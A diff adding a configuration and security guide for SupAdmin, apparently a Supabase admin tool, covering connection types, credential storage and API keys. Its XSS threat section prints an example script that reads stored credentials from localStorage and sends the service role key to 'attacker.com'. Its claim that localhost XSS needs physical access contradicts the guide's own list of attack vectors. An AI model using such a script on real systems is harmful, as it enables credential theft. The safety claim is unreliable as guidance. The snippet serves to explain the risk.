@@ -1,0 +1,656 @@
+# Configuration
+
+## Connection Types
+
+SupAdmin supports three types of PostgreSQL connections:
+
+### Direct Connection
+
+```
+postgresql://postgres:password@db.xxxxx.supabase.co:5432/postgres
+```
+
+**Use for:**
+- Long-running applications
+- Virtual machines
+- Containers with persistent connections
+
+### Transaction Pooler
+
+```
+postgresql://postgres.xxxxx:password@aws-0-eu-central-1.pooler.supabase.com:6543/postgres
+```
+
+**Use for:**
+- Serverless functions
+- Short-lived connections
+- Stateless applications
+
+### Session Pooler
+
+```
+postgresql://postgres.xxxxx:password@aws-0-eu-central-1.pooler.supabase.com:5432/postgres
+```
+
+**Use for:**
+- IPv4 networks only
+- Alternative to direct connection
+
+## Network Detection
+
+SupAdmin automatically detects your network type (IPv4/IPv6) and recommends the optimal connection method.
+
+## Security
+
+### Local-First Architecture
+
+SupAdmin uses a **zero-knowledge, local-first security model**:
+
+- All credentials stored in browser `localStorage` (base64 encoded)
+- Keys never sent to any server except your Supabase instance
+- No backend server involved in credential management
+- Complete data privacy and ownership
+
+### Understanding XSS Risk
+
+The primary security consideration is **Cross-Site Scripting (XSS)** attacks:
+
+**What is XSS?**
+- Malicious JavaScript executing in your browser
+- Can read `localStorage` and steal credentials
+- Possible through compromised dependencies, browser extensions, or domain compromise
+
+**Risk by Environment:**
+
+#### ✅ Localhost/Local Development (SAFE)
+
+- **Service Role Key: Recommended and Safe**
+- You control all code running in your browser
+- No untrusted scripts can execute
+- This is the **intended use case** for SupAdmin
+
+#### ⚠️ Public/Hosted Deployment (REQUIRES CAUTION)
+
+If deploying to a public domain:
+
+- **Use Anon Key + User Authentication only**
+- Never use Service Role key
+- Ensure domain security and review all dependencies
+- Consider XSS attack surface
+
+### Authentication Modes
+
+#### Service Role Key (Local Admin)
+
+```
+Mode: Service Role
+Authentication: Not required
+Access Level: Full (bypasses RLS)
+Security: ✅ Safe on localhost | ⚠️ Never on public domains
+Use Case: Database administration, local development
+```
+
+**When to use:**
+- Local development environment
+- Database administration tasks
+- Trusted local network only
+
+#### Anon Key + User Auth (Multi-User)
+
+```
+Mode: Anon Key
+Authentication: Email/Password required
+Access Level: RLS-protected, user-scoped
+Security: ✅ Safe for public deployment
+Use Case: End-user applications, hosted deployments
+```
+
+**When to use:**
+- Public website hosting
+- Multi-tenant applications
+- Production environments
+
+### Best Practices
+
+✅ **Do:**
+- Use Service Role key locally for full admin capabilities
+- Use Anon key + auth for public deployments
+- Regularly rotate API keys
+- Review browser extensions and dependencies
+- Monitor Supabase project activity
+
+❌ **Don't:**
+- Never commit API keys to version control
+- Never deploy Service Role keys to public domains
+- Don't use untrusted browser extensions when accessing sensitive data
+- Don't share credentials across untrusted networks
+
+### Why This Model?
+
+Traditional SaaS tools require you to **trust them** with your database credentials. SupAdmin's local-first approach means:
+
+- **Zero Trust Required**: We never see your credentials
+- **Complete Privacy**: All data stays on your machine
+- **No Vendor Lock-in**: Your credentials, your control
+- **Transparent Security**: Open source, auditable code
+
+The "risk" isn't the Service Role key itself - it's **where you use it**. On localhost, you control the environment. On a public domain, you increase the XSS attack surface.
+
+---
+
+## Security Deep Dive: Understanding the XSS Threat
+
+This section explains **why** storing a Service Role key on a public domain is dangerous, and **why** localhost use is safe.
+
+### The Threat: Cross-Site Scripting (XSS)
+
+**Cross-Site Scripting (XSS)** is when malicious JavaScript code executes in your browser without your knowledge. Once an attacker's script runs in your browser, it has the same permissions as your legitimate code - including access to `localStorage`.
+
+### The Attack Scenario: Public Deployment
+
+Imagine you deploy SupAdmin to a public URL like `https://admin.yourcompany.com` and use your **Service Role key**:
+
+#### Step 1: The Compromise
+Your site gets compromised through one of these vectors:
+- **Compromised npm Package**: A dependency you installed contains malicious code
+- **CDN Hijack**: A third-party script host (fonts, analytics) is compromised
+- **Supply Chain Attack**: A build tool or package is backdoored
+- **Browser Extension**: A malicious extension injects code into your page
+- **Domain Takeover**: An expired subdomain is registered by an attacker
+
+#### Step 2: The Code Injection
+The attacker's JavaScript executes in your browser:
+```javascript
+// Malicious script now running in your browser
+const credentials = localStorage.getItem('supabase-credentials');
+const serviceRoleKey = JSON.parse(atob(credentials)).serviceRoleKey;
+
+// Send to attacker's server
+fetch('https://attacker.com/steal', {
+  method: 'POST',
+  body: JSON.stringify({ key: serviceRoleKey, url: window.location.href })
+});
+```
+
+#### Step 3: Total Database Compromise ("God Mode")
+With your Service Role key, the attacker now has:
+
+✅ **Full Read Access**: Read ALL data from ALL tables (bypasses RLS)
+✅ **Full Write Access**: Insert, update, or delete ANY data
+✅ **Schema Control**: Drop tables, modify columns, change permissions
+✅ **Function Execution**: Call any database function with admin privileges
+✅ **Data Exfiltration**: Download your entire database
+✅ **Permanent Damage**: Delete everything or corrupt data irreversibly
+
+**This is "God Mode" - complete and unrestricted database access.**
+
+#### Real-World Impact
+- **Customer data stolen**: Names, emails, passwords, payment info
+- **Database wiped**: All tables dropped, backup required
+- **Backdoors installed**: Malicious functions or triggers persist
+- **Compliance violations**: GDPR, HIPAA, SOC2 breaches
+- **Business shutdown**: Recovery time, customer trust lost
+
+### Why Localhost is Safe
+
+When you run SupAdmin on `http://localhost:3030`:
+
+#### ✅ You Control All Code
+- Every file is on your machine
+- You review dependencies before installing
+- No remote code execution without your knowledge
+- Browser extensions only affect pages you visit
+
+#### ✅ Network Isolation
+- Localhost is not accessible from the internet
+- Attackers cannot inject scripts remotely
+- XSS attacks require physical access to your machine
+- Domain compromise is impossible (no domain!)
+
+#### ✅ Development Environment
+- You're actively developing/debugging
+- You notice unusual behavior immediately
+- Dependencies are version-locked and reviewed
+- Malicious packages are caught before deployment
+
+### The Technical Details
+
+#### Why localStorage?
+SupAdmin uses `localStorage` for a **zero-knowledge architecture**:
+- Your keys never touch our servers
+- Complete privacy and data ownership
+- No backend to compromise or trust
+- Fully transparent and auditable
+
+The trade-off is **you must secure your environment**. This is acceptable on localhost (trusted), but dangerous on public domains (untrusted).
+
+#### Base64 is NOT Encryption
+Credentials are stored as base64-encoded JSON:
+```javascript
+// localStorage['supabase-credentials']
+btoa(JSON.stringify({ url: '...', serviceRoleKey: 'eyJ...' }))
+```
+
+**Important**: Base64 is encoding, NOT encryption. Any JavaScript can decode it:
+```javascript
+atob(localStorage.getItem('supabase-credentials'))
+```
+
+This is intentional - we're not trying to hide from malicious scripts (impossible), we're trying to keep keys **on your machine** instead of our servers.
+
+### The Safe Alternative: Anon Key + RLS
+
+For public deployments, use **Anon Key with User Authentication**:
+
+#### How It Works
+1. User logs in with email/password
+2. Supabase issues a JWT token (short-lived, user-specific)
+3. All queries are RLS-protected (user can only see their data)
+4. Even if XSS steals the token, attacker only gets **that user's data**
+
+#### Limited Blast Radius
+If compromised via XSS:
+- ❌ Attacker cannot access other users' data
+- ❌ Attacker cannot drop tables or modify schema
+- ❌ Attacker's access expires when JWT expires (typically 1 hour)
+- ✅ Damage is limited to one user account
+
+### Decision Framework
+
+Use this flowchart to decide:
+
+```
+Are you running on localhost?
+├─ YES → Service Role Key ✅ SAFE (full admin access)
+└─ NO → Is it a public URL?
+    ├─ YES → Anon Key + User Auth ✅ SAFE (RLS-protected)
+    └─ NO → Private network with trusted users?
+        ├─ YES → Evaluate risk carefully ⚠️
+        └─ NO → Service Role Key ❌ DANGEROUS
+```
+
+### Common Misconceptions
+
+#### ❌ "But I'm using HTTPS"
+HTTPS protects data **in transit** (network), not **at rest** (localStorage) or **in use** (browser). XSS happens inside the browser, after HTTPS decryption.
+
+#### ❌ "But I only use trusted dependencies"
+Supply chain attacks are increasingly common. Even trusted packages can be compromised (e.g., event-stream, ua-parser-js incidents).
+
+#### ❌ "But I'll be careful"
+XSS prevention requires **perfect execution** - one mistake, one compromised dependency, one vulnerable browser extension = total compromise.
+
+#### ❌ "But my site is small/private"
+Automated scanners don't care about size. Bots continuously scan for vulnerabilities. If exposed to the internet, assume it will be found.
+
+### Recommendations
+
+#### For Database Administrators
+✅ Run SupAdmin locally with Service Role key
+✅ Access your admin panel via `http://localhost:3030`
+✅ Use SSH tunnels or VPNs if remote access needed
+✅ Never deploy admin tools to public domains
+
+#### For End-User Applications
+✅ Deploy with Anon Key only
+✅ Require user authentication (email/password)
+✅ Implement RLS policies for all tables
+✅ Monitor for unusual access patterns
+
+#### For Team Environments
+✅ Self-host on private network with access controls
+✅ Use VPN or zero-trust network access
+✅ Implement IP whitelisting and 2FA
+✅ Audit all dependencies and update regularly
+
+### Summary
+
+The danger isn't the Service Role key itself - it's **the combination of**:
+1. **Powerful key** (Service Role = God Mode)
+2. **Vulnerable storage** (localStorage = readable by any script)
+3. **Untrusted environment** (public domain = attack surface)
+
+**Localhost eliminates #3**, making the architecture safe. **Anon Key + RLS eliminates #1**, limiting damage if compromised.
+
+Choose your deployment model based on your threat model. For admin tools, **localhost is the right choice**.
+
+---
+
+## Working with New Supabase API Keys
+
+Supabase is transitioning from JWT-based keys to new API key formats:
+
+- **Legacy**: `eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...` (JWT format)
+- **New Format**: `sb_publishable_...` (anon) and `sb_secret_...` (service role)
+
+### Key Differences
+
+| Key Type | Format | Browser Safe? | Use Case |
+|----------|--------|---------------|----------|
+| `sb_publishable_*` | API Key | ✅ Yes | Client-side apps, mobile, web |
+| `sb_secret_*` | API Key | ❌ No | Server-side only (Node.js, Edge Functions) |
+| JWT `anon` | JWT Token | ✅ Yes | Legacy anon key (works everywhere) |
+| JWT `service_role` | JWT Token | ✅ Yes | Legacy service role (localhost only) |
+
+### Browser Limitation with `sb_secret_*` Keys
+
+**Important**: New `sb_secret_*` keys are blocked by browsers and only work in server-side environments (Node.js, Edge Functions, etc.).
+
+If you try to use an `sb_secret_*` key directly in SupAdmin, connection will fail because:
+- Browser User-Agent detection blocks the key
+- REST API calls return `401 Unauthorized`
+- This is a Supabase security feature, not a bug
+
+### Workaround: JWT Secret Method
+
+If you only have `sb_secret_*` keys available, you can use your **JWT secret** to generate custom tokens:
+
+#### How It Works
+
+1. Enter your `sb_secret_*` key in the connection form
+2. Provide your **JWT Secret** (found in Settings → API → JWT Secret)
+3. SupAdmin generates a service_role JWT token server-side
+4. The JWT token works in your browser with full admin privileges
+
+#### Step-by-Step
+
+```
+1. Go to your Supabase project → Settings → API
+2. Copy your sb_secret_* key (or keep using old service_role JWT)
+3. Copy your JWT Secret
+4. In SupAdmin connection form:
+   - Supabase URL: https://xxxxx.supabase.co
+   - API Key: sb_secret_xxxxxxxxx
+   - JWT Secret: your-jwt-secret-here
+5. Connect - a service_role token will be generated for you
+```
+
+#### Security Considerations
+
+**JWT Secret Access**:
+- JWT secret has same power as service_role key
+- Anyone with JWT secret can mint unlimited service_role tokens
+- Keep it as secure as your service_role key
+
+**When to Use**:
+- ✅ Local development on localhost
+- ✅ When you only have `sb_secret_*` keys and need browser access
+- ❌ Never on public deployments (same risk as service_role key)
+- ❌ Never commit JWT secrets to version control
+
+**Alternatives**:
+1. **Use legacy JWT keys**: If still available in your project, the old `service_role` JWT key works directly in browsers
+2. **Use `sb_publishable_*` + PostgreSQL password**: For admin access without exposing service role
+3. **Server-side proxy**: Keep secrets server-side, proxy all Supabase calls through your backend
+
+### ⚠️ New Supabase API Keys Limitation (WIP)
+
+**Current Status**: Partial Support - Server-Side Proxy in Progress
+
+#### The Problem
+
+New Supabase projects use `sb_secret_*` keys that are **blocked in browsers**. SupAdmin's frontend makes REST API calls using bearer tokens, which means:
+
+❌ `sb_secret_*` keys return `401 Unauthorized` in browser
+❌ PostgreSQL direct connection doesn't help (UI uses REST API, not SQL)
+❌ Most SupAdmin features won't work without a valid browser-compatible token
+
+#### Current Solutions
+
+**Option 1: JWT Secret Workaround** (Implemented, Experimental)
+
+If you have access to your JWT secret:
+1. Enter your `sb_secret_*` key in connection form
+2. Provide your JWT Secret (Settings → API → JWT Secret)
+3. SupAdmin generates a service_role JWT token server-side
+4. The generated JWT works in browser with full admin privileges
+
+**Option 2: Use Legacy JWT Keys** (If Available)
+
+If your project still has legacy keys:
+- Old `service_role` key format: `eyJhbGci...` (JWT format)
+- These work directly in browsers
+- Check Settings → API → Legacy API Keys tab
+
+**Option 3: Use Publishable Key** (Limited Access)
+
+For RLS-protected access only:
+- Use `sb_publishable_*` key
+- Requires user authentication (email/password)
+- Limited to what RLS policies allow
+
+#### What's NOT Working Yet
+
+🚧 **Server-Side Proxy** (In Development)
+- Proxy all Supabase REST calls through Next.js API routes
+- Keep `sb_secret_*` keys server-side only
+- Transparent to frontend - no code changes needed
+
+#### For Local Supabase Development
+
+When running `supabase start`, you get `sb_secret_*` keys that won't work in browser.
+
+**Temporary Solution**: 
+- Use the JWT secret workaround above
+- Or use publishable key + create a local user for testing
+
+**PostgreSQL Direct Connection** only helps for:
+- Server-side schema introspection (already implemented)
+- RPC functions that need direct DB access
+- NOT for the main UI (data grid, tables, SQL editor)
+
+### Local Supabase Development
+
+If you're running Supabase locally with `supabase start`, you need to understand JWT signing configuration:
+
+#### Understanding JWT Signing Keys
+
+**Modern Approach (Supabase v2.0+)**: Uses ECC (P-256) signing keys with key rotation support
+**Legacy Approach**: Uses shared HS256 secret (`jwt_secret`)
+
+#### Finding Your Local JWT Configuration
+
+Check your local Supabase config:
+
+```bash
+# View auth configuration
+cat supabase/config.toml | grep -A 20 "\[auth\]"
+```
+
+Default local `config.toml`:
+```toml
+[auth]
+enabled = true
+site_url = "http://127.0.0.1:3000"
+jwt_expiry = 3600
+
+# Modern: Path to signing keys (ECC P-256)
+# signing_keys_path = "./signing_keys.json"
+
+# Legacy: Shared secret (deprecated but still works)
+# jwt_secret = "your-super-secret-jwt-token-with-at-least-32-characters-long"
+
+enable_refresh_token_rotation = true
+refresh_token_reuse_interval = 10
+```
+
+#### Using Default Local Keys with SupAdmin
+
+When you run `supabase start`, it outputs connection details:
+
+```bash
+supabase start
+
+# Output includes:
+API URL: http://localhost:54321
+anon key: eyJhbGci... (signed with local key)
+service_role key: eyJhbGci... (signed with local key)
+```
+
+**Connect to SupAdmin:**
+- **URL**: `http://localhost:54321`
+- **API Key**: Use the `service_role` key from output above
+- No JWT secret needed - the keys are already signed!
+
+#### Generating Custom Signing Keys (Advanced)
+
+For custom local environments or production-like testing:
+
+**Method 1: Let Supabase Generate (Recommended)**
+
+```bash
+# Supabase CLI will auto-generate signing_keys.json on first start
+supabase start
+
+# The signing_keys.json file is created automatically with:
+# - Current key (active)
+# - Standby key (for rotation)
+```
+
+**Method 2: Manual Generation (ECC P-256)**
+
+If you need to generate keys manually:
+
+```bash
+# Generate private key
+openssl ecparam -genkey -name prime256v1 -noout -out ec_private.pem
+
+# Extract public key
+openssl ec -in ec_private.pem -pubout -out ec_public.pem
+
+# Convert to JWK format (requires jose-util or similar)
+# Or use Supabase CLI which handles this automatically
+```
+
+**Signing Keys JSON Structure:**
+
+```json
+{
+  "keys": [
+    {
+      "kid": "8bc3d820-aba6-4170-a598-dfea74fb4797",
+      "kty": "EC",
+      "use": "sig",
+      "alg": "ES256",
+      "crv": "P-256",
+      "x": "base64-encoded-x-coordinate",
+      "y": "base64-encoded-y-coordinate",
+      "d": "base64-encoded-private-key"
+    }
+  ]
+}
+```
+
+**Configure in `supabase/config.toml`:**
+
+```toml
+[auth]
+# Path to JWT signing key. DO NOT commit your signing keys file to git.
+signing_keys_path = "./signing_keys.json"
+
+# Token expiry (3600 = 1 hour, max 604800 = 1 week)
+jwt_expiry = 3600
+
+# Refresh token settings
+enable_refresh_token_rotation = true
+refresh_token_reuse_interval = 10
+```
+
+**Restart Supabase:**
+
+```bash
+supabase stop
+supabase start
+```
+
+#### Legacy JWT Secret (Deprecated)
+
+If using older Supabase versions or legacy mode:
+
+```toml
+[auth]
+# Legacy HS256 shared secret (deprecated)
+jwt_secret = "super-secret-jwt-token-with-at-least-32-characters-long"
+```
+
+The legacy JWT secret is still supported but:
+- New projects use ECC signing keys by default
+- Legacy secrets are being migrated to the new key system
+- Consider upgrading to signing keys for better security and rotation
+
+**To use legacy secret with SupAdmin:**
+1. Find `jwt_secret` in your `config.toml`
+2. In SupAdmin connection form, enter it in the "JWT Secret" field
+3. SupAdmin will generate a compatible HS256 token
+
+#### Key Rotation
+
+Modern signing keys support rotation without downtime:
+
+```bash
+# Supabase CLI handles rotation
+# 1. Current key signs new tokens
+# 2. Standby key is ready for rotation
+# 3. Old keys are kept for verification of existing tokens
+
+# View key status in Supabase Dashboard:
+# Settings → API → JWT Signing Keys
+```
+
+**Key States:**
+- **Current key**: Actively signing new JWTs
+- **Standby key**: Ready to become current
+- **Previously used**: Still verifies old tokens
+
+#### Security Best Practices
+
+**For Development:**
+- ✅ Default local keys are fine
+- ✅ Auto-generated signing keys work out of the box
+- ❌ Don't commit `signing_keys.json` to git
+- ❌ Don't reuse local keys in production
+
+**For Production-like Testing:**
+- ✅ Generate unique keys per environment
+- ✅ Use ECC (P-256) keys, not legacy HS256
+- ✅ Test key rotation procedures
+- ✅ Add `signing_keys.json` to `.gitignore`
+
+```bash
+# Add to .gitignore
+echo "signing_keys.json" >> .gitignore
+echo "supabase/signing_keys.json" >> .gitignore
+```
+
+**Key Files to Protect:**
+- `signing_keys.json` - Contains private keys
+- `jwt_secret` - Legacy shared secret
+- Never commit these to version control!
+
+### Recommended Configurations
+
+#### Local Admin (Full Access)
+```
+Mode: Service Role
+API Key: sb_secret_* (with JWT secret) OR legacy JWT service_role key
+Environment: localhost only
+Security: ✅ Safe for local development
+```
+
+#### Production Admin
+```
+Mode: Anon Key + PostgreSQL credentials
+API Key: sb_publishable_* (anon key)
+Database Password: Your Postgres password
+Environment: Can be deployed publicly
+Security: ✅ Uses server-side DB connection for admin ops
+```
+
+#### End Users
+```
+Mode: Anon Key + User Authentication
+API Key: sb_publishable_* OR legacy anon JWT
+Authentication: Email/password via Supabase Auth
+Environment: Production-safe
+Security: ✅ RLS-protected, user-scoped access
+```
